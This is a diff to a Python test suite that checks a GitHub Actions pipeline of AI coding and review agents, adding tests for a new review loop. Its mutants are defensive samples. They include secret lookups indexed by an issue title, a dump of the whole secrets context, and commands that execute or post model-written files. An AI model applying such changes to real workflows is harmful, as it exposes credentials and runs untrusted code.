@@ -71,6 +71,16 @@ TRUNK = '{"defaultBranchRef": {"name": "trunk"}}'
 FAKE_GH = """gh() { printf '%s\\0' "$@" >> "$GH_CALLS"; printf '\\n' >> "$GH_CALLS"; }
 export -f gh
 """
+# The review loop's jobs, by the names its plan froze (agent-workflows.test.sh
+# holds the same constants and the graph between them).
+REVIEW_JOBS = ("review-c1", "review-c2", "review-c3", "review-conflict")
+OPENROUTER_JOBS = ("openrouter-c1", "openrouter-refute-c1")
+REFEREE_JOBS = ("referee-c1", "referee-c2", "referee-c3")
+SANDBOX_JOBS = REFEREE_JOBS + ("conflict-resolve",)
+CLASSIFY_JOBS = ("classify-c1", "classify-c2")
+GATE_JOBS = ("final-verify", "final-verify-conflict")
+LOOP_JOBS = REVIEW_JOBS + OPENROUTER_JOBS + SANDBOX_JOBS + CLASSIFY_JOBS + GATE_JOBS
+OPENROUTER_STEP = {"openrouter-c1": "openrouter", "openrouter-refute-c1": "refute"}
 
 
 def evaluate(workflow, warmup=None, settings=None):
@@ -220,7 +230,10 @@ class ProbeVersion(Checker):
     def test_the_pin_comment_matches_the_probe_today(self):
         picker = READ_TEXT(ROOT / ".github/agent-pick-token")
         self.assertIn('PROBE_CLAUDE_CODE_VERSION="2.1.284"', picker)
-        self.assertEqual(READ_TEXT(WORKFLOW).count("# v1.0.236 (installs Claude Code 2.1.284)"), 3)
+        # One pin per Claude job: the implementer, the orchestrator, the
+        # reviews, the referees and the conflict resolution.
+        self.assertEqual(READ_TEXT(WORKFLOW).count("# v1.0.236 (installs Claude Code 2.1.284)"),
+                         2 + len(REVIEW_JOBS) + len(SANDBOX_JOBS))
 
     def test_every_pin_and_the_probe_moved_back_below_the_dev_model_are_rejected(self):
         """Pins and probe agreeing is not enough: below 2.1.284 the CLI does
@@ -280,7 +293,10 @@ class ShellReading(Checker):
                         'python3 -I .github/agent-neutralise < .agent-review/review.md > "$RUNNER_TEMP/posted-pr-body.md"',
                         'python3 .agent/setup.py',
                         'printf x > "$RUNNER_TEMP/posted-pr-body.md"',
-                        'echo "![x](u)" >> "$RUNNER_TEMP/posted-review.md"'):
+                        'echo "![x](u)" >> "$RUNNER_TEMP/posted-synthesis.md"',
+                        'python3 -I .github/agent-neutralise < .agent-review/review.md > "$RUNNER_TEMP/posted-synthesis.md"',
+                        'gh pr comment "$PR_URL" --body-file .agent-synthesis/synthesis.md',
+                        'bash .agent-synthesis/synthesis.md'):
             with self.subTest(command=command):
                 self.assert_verdict(self.publish_append(command), False)
 
@@ -421,9 +437,20 @@ class Secrets(Checker):
     once, in one pinned form, and nothing else looks anything up."""
 
     def test_secrets_are_held_per_job(self):
+        # The review loop: Claude's key and slots in Claude's jobs only, the
+        # OpenRouter key in its two jobs only, and no model secret at all in
+        # the classifiers, the gates and the synthesis.
         cases = (("agent", "OPENROUTER_API_KEY"), ("agent-opencode", "ANTHROPIC_API_KEY"),
                  ("agent-opencode", "CLAUDE_CODE_OAUTH_TOKEN"), ("agent-epic", "CLAUDE_CODE_OAUTH_TOKEN_2"),
-                 ("review", "OPENROUTER_API_KEY"), ("openrouter-review", "ANTHROPIC_API_KEY"),
+                 ("review-c1", "OPENROUTER_API_KEY"), ("review-conflict", "OPENROUTER_API_KEY"),
+                 ("review-c3", "CLAUDE_CODE_OAUTH_TOKEN_3"),
+                 ("openrouter-c1", "ANTHROPIC_API_KEY"), ("openrouter-refute-c1", "CLAUDE_CODE_OAUTH_TOKEN"),
+                 ("referee-c2", "OPENROUTER_API_KEY"), ("conflict-resolve", "OPENROUTER_API_KEY"),
+                 ("referee-c1", "CLAUDE_CODE_OAUTH_TOKEN"),
+                 ("classify-c1", "ANTHROPIC_API_KEY"), ("classify-c2", "OPENROUTER_API_KEY"),
+                 ("final-verify", "ANTHROPIC_API_KEY"), ("final-verify-conflict", "OPENROUTER_API_KEY"),
+                 ("final-verify", "CLAUDE_CODE_OAUTH_TOKEN_4"),
+                 ("synthesis", "ANTHROPIC_API_KEY"), ("synthesis", "OPENROUTER_API_KEY"),
                  ("lots", "OPENROUTER_API_KEY"), ("publish", "OPENROUTER_API_KEY"),
                  ("report", "ANTHROPIC_API_KEY"))
         for job, secret in cases:
@@ -437,14 +464,14 @@ class Secrets(Checker):
         """vela's form names all four slots, so every Claude runner holds them."""
         chain = ("${{ (needs.route.outputs.slot == '1' && secrets.CLAUDE_CODE_OAUTH_TOKEN) || "
                  "(needs.route.outputs.slot == '2' && secrets.CLAUDE_CODE_OAUTH_TOKEN_2) || '' }}")
-        for job in ("agent", "agent-epic", "review"):
+        for job in ("agent", "agent-epic") + REVIEW_JOBS + SANDBOX_JOBS:
             with self.subTest(job=job):
                 wf = mutated(lambda w: claude_step(w, job)["with"].__setitem__("claude_code_oauth_token", chain))
                 self.assert_fails_with(wf, "job `%s` references exactly" % job)
                 self.assert_fails_with(wf, "through the slot route picked")
 
     def test_model_token_bypassing_the_picked_slot_is_rejected(self):
-        for job in ("agent", "agent-epic", "review"):
+        for job in ("agent", "agent-epic") + REVIEW_JOBS + SANDBOX_JOBS:
             with self.subTest(job=job):
                 self.assert_fails_with(mutated(lambda w: claude_step(w, job)["with"].__setitem__(
                     "claude_code_oauth_token", "${{ secrets.CLAUDE_CODE_OAUTH_TOKEN_2 }}")),
@@ -457,22 +484,27 @@ class Secrets(Checker):
         self.assert_fails_with(wf, "the only dynamic secret reference")
 
     def test_dynamic_lookup_indexed_by_anything_else_is_rejected(self):
-        self.assert_fails_with(mutated(lambda w: claude_step(w, "review")["with"].__setitem__(
-            "claude_code_oauth_token",
-            "${{ secrets[format('CLAUDE_CODE_OAUTH_TOKEN{0}', github.event.issue.title)] }}")),
-            "in its one pinned form")
+        for job in ("review-c2", "referee-c3"):
+            with self.subTest(job=job):
+                self.assert_fails_with(mutated(lambda w: claude_step(w, job)["with"].__setitem__(
+                    "claude_code_oauth_token",
+                    "${{ secrets[format('CLAUDE_CODE_OAUTH_TOKEN{0}', github.event.issue.title)] }}")),
+                    "in its one pinned form")
 
     def test_dynamic_lookup_under_an_innocent_key_or_in_another_job_is_rejected(self):
-        for job, step_id in (("agent", "snapshot"), ("openrouter-review", "openrouter"),
-                             ("route", "select")):
+        for job, step_id in (("agent", "snapshot"), ("openrouter-c1", "openrouter"),
+                             ("openrouter-refute-c1", "refute"), ("classify-c1", "classify"),
+                             ("final-verify", "select"), ("synthesis", "decide"), ("route", "select")):
             with self.subTest(job=job):
                 self.assert_fails_with(mutated(lambda w: step(w, job, step_id).setdefault(
                     "env", {}).__setitem__("LABEL", DYNAMIC)), "the only dynamic secret reference")
 
     def test_the_secrets_context_dumped_is_rejected(self):
-        self.assert_fails_with(mutated(lambda w: claude_step(w, "review")["with"].__setitem__(
-            "claude_code_oauth_token", "${{ fromJSON(toJSON(secrets)).CLAUDE_CODE_OAUTH_TOKEN }}")),
-            "the only dynamic secret reference")
+        for job in ("review-c1", "referee-c1"):
+            with self.subTest(job=job):
+                self.assert_fails_with(mutated(lambda w: claude_step(w, job)["with"].__setitem__(
+                    "claude_code_oauth_token", "${{ fromJSON(toJSON(secrets)).CLAUDE_CODE_OAUTH_TOKEN }}")),
+                    "the only dynamic secret reference")
 
     def test_an_arbitrary_secret_as_a_model_credential_is_rejected(self):
         # Each input mutated ALONE, so the check that fired is the one named.
@@ -546,7 +578,7 @@ class Readiness(Checker):
         cases = (({"ROUTER_KEY": "r", "MODEL_KEY": "k"}, "true", None),
                  ({"ROUTER_KEY": "r", "MODEL_3_TOKEN": "t"}, "true", None),
                  ({"MODEL_KEY": "k"}, "false", "OPENROUTER_API_KEY"),
-                 ({"ROUTER_KEY": "r"}, "false", "review job"),
+                 ({"ROUTER_KEY": "r"}, "false", "review before publish"),
                  ({}, "false", "OPENROUTER_API_KEY"),
                  ({"ROUTER_KEY": "r", "MODEL_KEY": "k", "MODEL_TOKEN": "t"}, "false", "silently ignored"))
         for present, ready, problem in cases:
@@ -621,7 +653,64 @@ class Route(Checker):
 
         self.cases(((move("pick", "gate"), "in that order"), (move("gate", "contract"), "in that order"),
                     (move("gate", "plan"), "in that order"), (move("configured", "select"), "in that order"),
-                    (move("contract", "plan"), "in that order")))
+                    (move("contract", "plan"), "in that order"),
+                    (move("review-config", "configured"), "in that order"),
+                    (move("gate", "review-config"), "in that order")))
+
+    def test_the_review_config_refusals_weakened_are_rejected(self):
+        """Review before publish's two variables are refused before any read
+        or spend (vela ledger #11, #17): each mutant of the step that reads
+        them, run by the suite on every value, loses the refusal it names."""
+        for var, expect in (("vars.AGENT_REVIEW_MAX_CYCLES", "route refuses AGENT_REVIEW_MAX_CYCLES outside 0..3"),
+                            ("vars.OPENROUTER_REVIEW_MODEL", "route refuses an anthropic/* OpenRouter review model")):
+            def readers(wf, var=var):
+                return [s for s in job_steps(wf, "route") if var in yaml.safe_dump(s.get("env") or {})]
+
+            def gone(wf, var=var):
+                for st in readers(wf):
+                    st["env"] = {k: v for k, v in st["env"].items() if var not in str(v)}
+
+            def ignorable(wf, var=var):
+                for st in readers(wf):
+                    st["continue-on-error"] = True
+
+            def unwired(wf, var=var):
+                for st in readers(wf):
+                    wf["jobs"]["route"]["outputs"]["problem"] = wf["jobs"]["route"]["outputs"]["problem"].replace(
+                        " || steps.%s.outputs.problem" % st["id"], "")
+
+            def permissive(wf, var=var):
+                for st in readers(wf):
+                    st["run"] = 'echo "cycles=${AGENT_REVIEW_MAX_CYCLES:-1}" >> "$GITHUB_OUTPUT"\n'
+
+            for mutate in (gone, ignorable, unwired, permissive):
+                with self.subTest(var=var, mutation=mutate.__name__):
+                    self.assertTrue(readers(BASE), "no route step reads %s" % var)
+                    self.assert_fails_with(mutated(mutate), expect)
+
+        def a_fourth_cycle(wf):
+            st = step(wf, "route", "review-config")
+            st["run"] = st["run"].replace('[ "$cycles" != 3 ]', '[ "$cycles" != 3 ] && [ "$cycles" != 4 ]', 1)
+
+        def the_alias_form(wf):
+            st = step(wf, "route", "review-config")
+            st["run"] = "".join(l for l in st["run"].splitlines(True) if '"${model%%[!~]*}"' not in l)
+
+        def case_sensitive(wf):
+            st = step(wf, "route", "review-config")
+            st["run"] = st["run"].replace(" | tr '[:upper:]' '[:lower:]'", "", 1)
+
+        def cycles_hardwired(wf):
+            wf["jobs"]["route"]["outputs"]["cycles"] = "3"
+
+        for mutate, expect in ((a_fourth_cycle, "route refuses AGENT_REVIEW_MAX_CYCLES outside 0..3"),
+                               (the_alias_form, "route refuses an anthropic/* OpenRouter review model"),
+                               (case_sensitive, "route refuses an anthropic/* OpenRouter review model"),
+                               (cycles_hardwired, "route outputs the cycles review-config allowed")):
+            with self.subTest(mutation=mutate.__name__):
+                wf = mutated(mutate)
+                self.assertNotEqual(wf, BASE, "the mutant changed nothing")
+                self.assert_fails_with(wf, expect)
 
     def test_route_step_inputs_misfed_are_rejected(self):
         def select_skippable(wf):
@@ -654,6 +743,10 @@ class Route(Checker):
             wf["jobs"]["route"]["outputs"]["problem"] = wf["jobs"]["route"]["outputs"]["problem"].replace(
                 " || steps.gate.outputs.problem", "")
 
+        def problem_drops_review_config(wf):
+            wf["jobs"]["route"]["outputs"]["problem"] = wf["jobs"]["route"]["outputs"]["problem"].replace(
+                " || steps.review-config.outputs.problem", "")
+
         def no_slot_index(wf):
             del wf["jobs"]["route"]["outputs"]["slot_index"]
 
@@ -670,6 +763,7 @@ class Route(Checker):
                     (upload_always, "the only upload in `route` is the epic plan"),
                     (problem_folds_pick, "a pick refusal is not folded into it"),
                     (problem_drops_gate, "carries every refusal made before a model"),
+                    (problem_drops_review_config, "carries every refusal made before a model"),
                     (no_slot_index, "route outputs the pick's `slot_index`"),
                     (timeout, "15 minutes")))
 
@@ -976,7 +1070,10 @@ class GateReady(Checker):
              "RUNTIME": "claude", "EPIC": "false", "REPRODUCTION": "false", "RED_LOTS": "",
              "AGENT_TOOLCHAIN_AGENT": "configured", "AGENT_TOOLCHAIN_OPENCODE": "configured",
              "AGENT_TOOLCHAIN_EPIC": "configured", "AGENT_CAN_RUN_TESTS_AGENT": "true",
-             "AGENT_CAN_RUN_TESTS_OPENCODE": "true", "AGENT_CAN_RUN_TESTS_EPIC": "true"}
+             "AGENT_CAN_RUN_TESTS_OPENCODE": "true", "AGENT_CAN_RUN_TESTS_EPIC": "true",
+             # Review before publish's two toolchains, and the cycles route's
+             # review-config allowed.
+             "AGENT_TOOLCHAIN_REFEREE": "configured", "AGENT_TOOLCHAIN_FINAL": "configured", "CYCLES": "1"}
 
     def gate(self, make_status=0, allowed="src/\n", **overrides):
         with tempfile.TemporaryDirectory() as tmp:
@@ -1031,6 +1128,34 @@ class GateReady(Checker):
         for overrides, words in cases:
             with self.subTest(**overrides):
                 self.assert_refused(self.gate(**overrides), words)
+
+    def test_the_review_loops_placeholder_toolchains_are_refused(self):
+        """The final gate runs gate.yml's gate on every run, the referees and
+        the conflict resolution the project's tests unless the kill switch
+        turns them off: either toolchain still a placeholder is refused
+        before any spend, the referees' whatever cycles say but 0."""
+        final = "`final-verify` and `final-verify-conflict` jobs' toolchain"
+        referee = "the referee and `conflict-resolve` jobs' toolchain"
+        cases = [({"AGENT_TOOLCHAIN_FINAL": v, "CYCLES": c}, final)
+                 for v in ("placeholder", "", "Configured") for c in ("0", "1", "3")]
+        cases += [({"AGENT_TOOLCHAIN_REFEREE": v, "CYCLES": c}, referee)
+                  for v in ("placeholder", "", "yes") for c in ("1", "2", "3", "", "x")]
+        cases += [({"AGENT_TOOLCHAIN_REFEREE": "placeholder", "RUNTIME": "openrouter"}, referee),
+                  ({"AGENT_TOOLCHAIN_FINAL": "placeholder", "EPIC": "true"}, final)]
+        for overrides, words in cases:
+            with self.subTest(**overrides):
+                self.assert_refused(self.gate(**overrides), words)
+
+    def test_the_kill_switch_needs_no_referee_toolchain(self):
+        """The allow case: AGENT_REVIEW_MAX_CYCLES=0 runs no referee and no
+        conflict resolution, so their placeholder toolchain refuses nothing —
+        the final gate's still has to be set up."""
+        for overrides in ({"AGENT_TOOLCHAIN_REFEREE": "placeholder", "CYCLES": "0"},
+                          {"AGENT_TOOLCHAIN_REFEREE": "", "CYCLES": "0", "RUNTIME": "openrouter"},
+                          {"AGENT_TOOLCHAIN_REFEREE": "placeholder", "CYCLES": "0", "EPIC": "true"}):
+            with self.subTest(**overrides):
+                result, output, _ = self.gate(**overrides)
+                self.assertEqual((result.returncode, output), (0, ""), result.stderr)
 
     def test_only_the_selected_implementers_toolchain_matters(self):
         result, _, _ = self.gate(AGENT_TOOLCHAIN_OPENCODE="placeholder", AGENT_TOOLCHAIN_EPIC="placeholder")
@@ -1147,6 +1272,14 @@ class GateReady(Checker):
         def no_epic(wf):
             del step(wf, "route", "gate")["env"]["EPIC"]
 
+        def cycles_literal(wf):
+            # The kill switch read as always on, whatever route allowed: the
+            # referees' placeholder toolchain would never be refused.
+            step(wf, "route", "gate")["env"]["CYCLES"] = "0"
+
+        def no_cycles(wf):
+            del step(wf, "route", "gate")["env"]["CYCLES"]
+
         def no_client_id(wf):
             del step(wf, "route", "gate")["env"]["AGENT_APP_CLIENT_ID"]
 
@@ -1160,6 +1293,8 @@ class GateReady(Checker):
                     (run("bash -n .github/agent-gate-ready\n"), "calls the tested script"),
                     (skippable, "cannot be ignored"), (conditional, "whenever the lane is configured"),
                     (misfed, "handed the runtime, the epic flag"), (no_epic, "handed the runtime, the epic flag"),
+                    (cycles_literal, "handed the runtime, the epic flag"),
+                    (no_cycles, "handed the runtime, the epic flag"),
                     (no_client_id, "handed the runtime, the epic flag"),
                     (client_id_from_a_secret, "handed the runtime, the epic flag"),
                     (warning_unreported, "route outputs the readiness check's App warning")))
@@ -1202,7 +1337,16 @@ class Mirrors(Checker):
             step(wf, "agent", "snapshot")["env"]["AGENT_CAN_RUN_TESTS"] = "true"
 
         def in_the_review(wf):
-            wf["jobs"]["review"]["env"]["AGENT_TOOLCHAIN"] = "configured"
+            wf["jobs"]["review-c1"]["env"]["AGENT_TOOLCHAIN"] = "configured"
+
+        def in_the_synthesis(wf):
+            wf["jobs"]["synthesis"]["env"] = {"AGENT_TOOLCHAIN": "configured"}
+
+        def tests_on_a_referee(wf):
+            wf["jobs"]["referee-c2"]["env"]["AGENT_CAN_RUN_TESTS"] = "true"
+
+        def loop_mirror_dropped(wf):
+            del wf["jobs"]["route"]["env"]["AGENT_TOOLCHAIN_FINAL"]
 
         def in_the_workflow(wf):
             wf["env"] = {"AGENT_TOOLCHAIN": "configured"}
@@ -1210,11 +1354,35 @@ class Mirrors(Checker):
         def extra_route_env(wf):
             wf["jobs"]["route"]["env"]["EXTRA"] = "x"
 
+        only = "set on the implementer jobs, the review loop's toolchain jobs and route's mirrors only"
         self.cases(((dropped, "route's AGENT_CAN_RUN_TESTS_EPIC mirrors"),
-                    (in_a_step, "set on the implementer jobs and route's mirrors only"),
-                    (in_the_review, "set on the implementer jobs and route's mirrors only"),
-                    (in_the_workflow, "set on the implementer jobs and route's mirrors only"),
-                    (extra_route_env, "route's env is its two models and the six mirrors")))
+                    (in_a_step, only), (in_the_review, only), (in_the_synthesis, only), (in_the_workflow, only),
+                    (tests_on_a_referee, "job `referee-c2` owes no RED run"),
+                    (loop_mirror_dropped, "route's AGENT_TOOLCHAIN_FINAL mirrors it"),
+                    (extra_route_env, "route's env is its two models, the six implementer mirrors")))
+
+    def test_a_loop_mirror_disagreeing_with_one_of_its_jobs_is_rejected(self):
+        """One value per kind: the three referees and the conflict resolution
+        share AGENT_TOOLCHAIN_REFEREE, the two gates AGENT_TOOLCHAIN_FINAL."""
+        for job, mirror in (("referee-c1", "REFEREE"), ("referee-c3", "REFEREE"), ("conflict-resolve", "REFEREE"),
+                            ("final-verify", "FINAL"), ("final-verify-conflict", "FINAL")):
+            with self.subTest(job=job, side="job"):
+                self.assert_fails_with(
+                    mutated(lambda wf: wf["jobs"][job]["env"].__setitem__("AGENT_TOOLCHAIN", "configured")),
+                    "job `%s` declares AGENT_TOOLCHAIN as `placeholder` or `configured`, and route's "
+                    "AGENT_TOOLCHAIN_%s mirrors it" % (job, mirror))
+        with self.subTest(side="route"):
+            self.assert_fails_with(
+                mutated(lambda wf: wf["jobs"]["route"]["env"].__setitem__("AGENT_TOOLCHAIN_REFEREE", "configured")),
+                "and route's AGENT_TOOLCHAIN_REFEREE mirrors it")
+
+    def test_a_loop_kind_configured_together_remains_allowed(self):
+        def mutate(wf):
+            for job in SANDBOX_JOBS + GATE_JOBS:
+                wf["jobs"][job]["env"]["AGENT_TOOLCHAIN"] = "configured"
+            wf["jobs"]["route"]["env"]["AGENT_TOOLCHAIN_REFEREE"] = "configured"
+            wf["jobs"]["route"]["env"]["AGENT_TOOLCHAIN_FINAL"] = "configured"
+        self.assert_allowed(mutated(mutate))
 
 
 class Implementers(Checker):
@@ -1788,7 +1956,8 @@ class PublishTripwire(GitFixtures, Checker):
 
     def test_publish_refuses_a_key_shape_and_never_prints_it(self):
         run = self.tripwire(BASE)["run"]
-        for where in (None, "prose", "body", "composed", "no-composed", "red", "patch", "binary", "alphabet"):
+        for where in (None, "prose", "body", "composed", "no-composed", "synthesis", "no-synthesis", "red", "patch",
+                      "binary", "alphabet"):
             with self.subTest(where=where), tempfile.TemporaryDirectory() as tmp:
                 env = self.git_fixture(tmp)
                 t = Path(tmp)
@@ -1801,6 +1970,11 @@ class PublishTripwire(GitFixtures, Checker):
                 if where != "no-composed":
                     (t / ".agent-pr").mkdir()
                     (t / ".agent-pr/pr-body.md").write_text("body\n" + (KEY if where == "composed" else ""))
+                # The one review comment the synthesis job hands publish:
+                # absent, the scan cannot vouch for it either.
+                if where != "no-synthesis":
+                    (t / ".agent-synthesis").mkdir()
+                    (t / ".agent-synthesis/synthesis.md").write_text("review\n" + (KEY if where == "synthesis" else ""))
                 if where == "prose":
                     (t / "src.txt").write_text(PROSE)
                 if where == "red":
@@ -1913,7 +2087,7 @@ class PublishTripwire(GitFixtures, Checker):
             wf["jobs"]["publish"]["outputs"]["problem"] = "${{ steps.cap.outputs.problem }}"
 
         self.cases(((any_type, "exact allowlisted block"), (echoed, "exact allowlisted block"),
-                    (no_problem, "carries the cap's refusal, the default branch's fetch, the guards' "
+                    (no_problem, "carries the cap's refusal, the parent's, the guards' "
                                  "reading, the migration check's, the commit type's")))
 
     def test_a_retired_change_class_anywhere_in_github_is_rejected(self):
@@ -1926,8 +2100,10 @@ class PublishTripwire(GitFixtures, Checker):
 
 
 class PublishBase(GitFixtures, Checker):
-    """publish builds on the default branch as it stands now when the patch
-    applies there, and every guard reads the index that is pushed."""
+    """publish builds on the parent the review gated on — the synthesis'
+    decision — and nowhere else: a parent the default branch does not hold,
+    or one the final candidate does not apply to, refuses; and every guard
+    reads the index that is pushed (vela ledger #5, #23)."""
 
     VERIFY = "Verify the patch in a throwaway index"
 
@@ -1973,16 +2149,30 @@ class PublishBase(GitFixtures, Checker):
         (work / ".agent/agent.patch").write_text(patch_text)
         (work / ".agent-pr").mkdir()
         (work / ".agent-pr/pr-body.md").write_text("Body.\n\nCloses #29\n")
+        (work / ".agent-synthesis").mkdir()
+        (work / ".agent-synthesis/synthesis.md").write_text("Review.\n")
         (Path(tmp) / "rt").mkdir()
         env.update(RUNNER_TEMP=str(Path(tmp) / "rt"), BASE="main", EVENT_SHA=event)
         return work, env, event, main
 
-    def run_base(self, work, env, run=None):
-        """`base`, then the PARENT expression as the runner resolves it."""
-        result = run_bash(run or step(BASE, "publish", "base")["run"], str(work), env)
+    def run_base(self, work, env, gated, run=None):
+        """`base`, handed `gated` as the synthesis' parent, then PARENT as the
+        runner resolves the one expression every guard reads: base's own
+        `parent` output, which it writes only once every check held."""
+        Path(env["GITHUB_OUTPUT"]).write_text("")
+        result = run_bash(run or step(BASE, "publish", "base")["run"], str(work), dict(env, GATED=gated))
         outputs = dict(l.split("=", 1) for l in Path(env["GITHUB_OUTPUT"]).read_text().splitlines() if "=" in l)
-        parent = "refs/remotes/origin/main" if outputs.get("rebased") == "true" else "HEAD"
-        return result, outputs, dict(env, PARENT=parent)
+        expr = " ".join(str(named(BASE, "publish", self.VERIFY)["env"]["PARENT"]).split())
+        self.assertEqual(expr, "${{ steps.base.outputs.parent }}")
+        return result, outputs, dict(env, PARENT=outputs.get("parent", ""))
+
+    @staticmethod
+    def side_commit(work, env):
+        """A commit the default branch does not hold: what a parent that never
+        was the default branch's looks like to publish."""
+        git = lambda *a: subprocess.run(["git", "-C", str(work)] + list(a), env=env, check=True,
+                                        capture_output=True, text=True).stdout.strip()
+        return git("commit-tree", git("write-tree"), "-p", "HEAD", "-m", "not on main")
 
     def build(self, work, env):
         build = run_bash(step(BASE, "publish", "build")["run"], str(work),
@@ -1992,11 +2182,11 @@ class PublishBase(GitFixtures, Checker):
         return lambda *a: subprocess.run(["git", "-C", str(work)] + list(a), env=env, check=True,
                                          capture_output=True, text=True).stdout.strip(), commit
 
-    def test_publish_builds_on_the_current_default_branch_when_the_patch_applies(self):
+    def test_publish_builds_on_the_parent_the_gate_chose(self):
         """vela run 36889292409's shape: the default branch changed a workflow
-        file after the run started. The patch applies there, so the commit is
-        built on it and carries its workflow file unchanged, and every guard's
-        diff is the patch alone."""
+        file after the run started, and the gate ran on the default branch as
+        it is now: the commit is built on that parent and carries its workflow
+        file unchanged, and every guard's diff is the patch alone."""
         def main_edit(t):
             (t / ".github/workflows").mkdir(parents=True)
             (t / ".github/workflows/x.yml").write_text("name: x\n")
@@ -2006,8 +2196,8 @@ class PublishBase(GitFixtures, Checker):
 
         with tempfile.TemporaryDirectory() as tmp:
             work, env, event, main = self.scratch(tmp, main_edit, patch_edit)
-            result, outputs, env = self.run_base(work, env)
-            self.assertEqual((result.returncode, outputs.get("rebased")), (0, "true"), result.stderr)
+            result, outputs, env = self.run_base(work, env, main)
+            self.assertEqual((result.returncode, outputs), (0, {"parent": main}), result.stderr)
             self.assertEqual((work / ".agent-pr/pr-body.md").read_text(), "Body.\n\nCloses #29\n")
             self.assertFalse((Path(env["RUNNER_TEMP"]) / "agent.idx").exists(), "the scratch index is removed")
             # The boundary step, run as it is, with a stub boundary recording
@@ -2054,10 +2244,10 @@ class PublishBase(GitFixtures, Checker):
                 (t / ".github/agent-migrations").write_text("# main's list\n")
 
             with self.subTest(narrowed=narrowed), tempfile.TemporaryDirectory() as tmp:
-                work, env, _, _ = self.scratch(tmp, main_edit, patch_edit, event_edit)
+                work, env, _, main = self.scratch(tmp, main_edit, patch_edit, event_edit)
                 env["PATH"] = tool_path("git", "jq", "python3")
-                result, outputs, env = self.run_base(work, env)
-                self.assertEqual((result.returncode, outputs.get("rebased")), (0, "true"), result.stderr)
+                result, outputs, env = self.run_base(work, env, main)
+                self.assertEqual((result.returncode, outputs), (0, {"parent": main}), result.stderr)
                 # The event checkout still grants b.txt: a guard read from it would pass.
                 self.assertIn("b.txt", (work / ".github/agent-allowed-paths").read_text())
                 taken = run_bash(guards["run"], str(work), dict(env, GUARDS=guards["env"]["GUARDS"]))
@@ -2076,18 +2266,37 @@ class PublishBase(GitFixtures, Checker):
         the reason reaches `report`."""
         guards = step(BASE, "publish", "guards")
         with tempfile.TemporaryDirectory() as tmp:
-            work, env, _, _ = self.scratch(tmp, lambda t: (t / "c.txt").write_text("c\n"),
-                                           lambda t: (t / "b.txt").write_text("b2\n"))
-            result, outputs, env = self.run_base(work, env)
+            work, env, _, main = self.scratch(tmp, lambda t: (t / "c.txt").write_text("c\n"),
+                                              lambda t: (t / "b.txt").write_text("b2\n"))
+            result, outputs, env = self.run_base(work, env, main)
             self.assertEqual(result.returncode, 0, result.stderr)
             taken = run_bash(guards["run"], str(work), dict(env, GUARDS=guards["env"]["GUARDS"]))
             self.assertNotEqual(taken.returncode, 0)
             self.assertIn("problem=.github/agent-write-boundary could not be read from the commit the patch is "
                           "built on", Path(env["GITHUB_OUTPUT"]).read_text())
 
-    def test_publish_falls_back_to_the_event_commit_and_says_so(self):
-        """A patch the default branch has moved under: built on the event's
-        commit, as before, and the composed body opens by saying so."""
+    def test_publish_refuses_a_parent_the_default_branch_does_not_hold(self):
+        """Never re-parented silently (vela ledger #5, #23): a parent that is
+        not an ancestor of the default branch as publish fetches it, none at
+        all, or anything but a commit's forty hex digits, refuses with a
+        problem `report` can word, and the body is left as `body` wrote it."""
+        with tempfile.TemporaryDirectory() as tmp:
+            work, env, event, main = self.scratch(tmp, lambda t: (t / "c.txt").write_text("c\n"),
+                                                  lambda t: (t / "b.txt").write_text("b2\n"))
+            for gated in (self.side_commit(work, env), "", "HEAD", "refs/remotes/origin/main", main[:12],
+                          main + "\n"):
+                with self.subTest(gated=gated or "none"):
+                    result, outputs, _ = self.run_base(work, env, gated)
+                    self.assertNotEqual(result.returncode, 0)
+                    self.assertTrue(outputs.get("problem"), outputs)
+                    self.assertNotIn("parent", outputs)
+                    self.assertEqual((work / ".agent-pr/pr-body.md").read_text(), "Body.\n\nCloses #29\n")
+
+    def test_publish_builds_on_the_runs_own_base_when_the_synthesis_chose_it(self):
+        """The allow case beside the refusals: the default branch moved and no
+        resolution was gated, so the synthesis chose the run's own base — an
+        ancestor of the default branch — and the candidate applies there. The
+        commit is built on it, the draft the synthesis decided saying so."""
         def main_edit(t):
             (t / "b.txt").write_text("b, main\n")
 
@@ -2096,35 +2305,50 @@ class PublishBase(GitFixtures, Checker):
 
         with tempfile.TemporaryDirectory() as tmp:
             work, env, event, main = self.scratch(tmp, main_edit, patch_edit)
-            result, outputs, env = self.run_base(work, env)
-            self.assertEqual((result.returncode, outputs.get("rebased")), (0, "false"), result.stderr)
-            body = (work / ".agent-pr/pr-body.md").read_text()
-            self.assertTrue(body.startswith("> [!NOTE]\n> Built on `%s`, the commit this run started from: "
-                                            "the default branch moved and the patch does not apply on it" % event),
-                            body)
-            self.assertTrue(body.endswith("Body.\n\nCloses #29\n"), body)
-            self.assertEqual(env["PARENT"], "HEAD")
+            result, outputs, env = self.run_base(work, env, event)
+            self.assertEqual((result.returncode, outputs), (0, {"parent": event}), result.stderr)
+            self.assertEqual((work / ".agent-pr/pr-body.md").read_text(), "Body.\n\nCloses #29\n")
             idx = dict(env, GIT_INDEX_FILE=str(Path(env["RUNNER_TEMP"]) / "agent.idx"))
-            for argv in (["git", "read-tree", "HEAD"],
+            for argv in (["git", "read-tree", event],
                          ["git", "apply", "--cached", "--whitespace=nowarn", ".agent/agent.patch"]):
                 subprocess.run(argv, cwd=work, env=idx, check=True, capture_output=True)
             git, commit = self.build(work, env)
             self.assertEqual(git("log", "-1", "--format=%P", commit), event)
 
+    def test_publish_refuses_a_candidate_that_does_not_apply_to_its_parent(self):
+        """The gated parent and the final candidate disagree — the candidate
+        does not apply there — so nothing is published, rather than a tree no
+        gate ran on."""
+        def main_edit(t):
+            (t / "b.txt").write_text("b, main\n")
+
+        def patch_edit(t):
+            (t / "b.txt").write_text("b, patched\n")
+
+        with tempfile.TemporaryDirectory() as tmp:
+            work, env, event, main = self.scratch(tmp, main_edit, patch_edit)
+            result, outputs, _ = self.run_base(work, env, main)
+            self.assertNotEqual(result.returncode, 0)
+            self.assertIn("does not apply to the commit the review gated on", outputs.get("problem", ""))
+            self.assertNotIn("parent", outputs)
+            self.assertFalse((Path(env["RUNNER_TEMP"]) / "agent.idx").exists(), "the scratch index is removed")
+
     def test_publish_refuses_when_the_default_branch_cannot_be_fetched(self):
         with tempfile.TemporaryDirectory() as tmp:
             work, env, _, _ = self.scratch(tmp, lambda t: (t / "c.txt").write_text("c\n"),
                                            lambda t: (t / "b.txt").write_text("b2\n"))
-            result = run_bash(step(BASE, "publish", "base")["run"], str(work), dict(env, BASE="no-such-branch"))
+            work_main = subprocess.run(["git", "-C", str(work), "rev-parse", "refs/remotes/origin/main"], env=env,
+                                       check=True, capture_output=True, text=True).stdout.strip()
